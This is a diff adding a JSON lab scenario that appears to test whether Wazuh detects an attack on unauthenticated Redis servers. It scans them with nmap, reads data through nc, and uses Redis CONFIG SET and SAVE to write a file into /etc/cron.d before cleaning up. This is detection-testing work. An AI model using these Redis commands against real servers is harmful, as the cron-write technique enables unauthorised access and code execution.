@@ -1,0 +1,56 @@
+{
+  "steps": [
+    {
+      "title": "Find the open databases",
+      "on_node": "kali",
+      "command": "nmap -Pn -p 22,6379 cache01 cache02 | tee /tmp/scan.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "[ \"$(grep -c '^6379/tcp *open' /tmp/scan.txt)\" = 2 ]"
+      }
+    },
+    {
+      "title": "Read what is in the first one",
+      "on_node": "kali",
+      "command": "printf 'GET cart:1042\\r\\nQUIT\\r\\n' | timeout 8 nc cache01 6379 | tee /tmp/cart.txt",
+      "verify": {
+        "kind": "exec",
+        "on_node": "kali",
+        "command": "grep -q tea /tmp/cart.txt"
+      }
+    },
+    {
+      "title": "Let Redis write a harmless file where cron looks",
+      "on_node": "kali",
+      "command": "printf 'CONFIG SET dir /etc/cron.d\\r\\nCONFIG SET dbfilename lab-note\\r\\nSAVE\\r\\nCONFIG SET dir /var/lib/redis\\r\\nCONFIG SET dbfilename dump.rdb\\r\\nQUIT\\r\\n' | timeout 8 nc cache01 6379",
+      "verify": {
+        "kind": "exec",
+        "on_node": "cache01",
+        "command": "test -s /etc/cron.d/lab-note"
+      }
+    },
+    {
+      "title": "Wazuh saw the new file",
+      "verify": {
+        "kind": "exec",
+        "on_node": "wazuh-manager",
+        "command": "for i in $(seq 1 15); do tail -c 20000000 /var/ossec/logs/alerts/alerts.json | grep '/etc/cron.d/lab-note' | grep '\"name\":\"cache01\"' | grep -q . && exit 0; sleep 4; done; exit 1"
+      }
+    },
+    {
+      "title": "Take the file away again",
+      "on_node": "cache01",
+      "command": "rm -f /etc/cron.d/lab-note",
+      "verify": {
+        "kind": "exec",
+        "on_node": "cache01",
+        "command": "test ! -e /etc/cron.d/lab-note"
+      }
+    }
+  ],
+  "break": {
+    "on_node": "cache02",
+    "command": "redis-cli config set requirepass closed-now"
+  }
+}
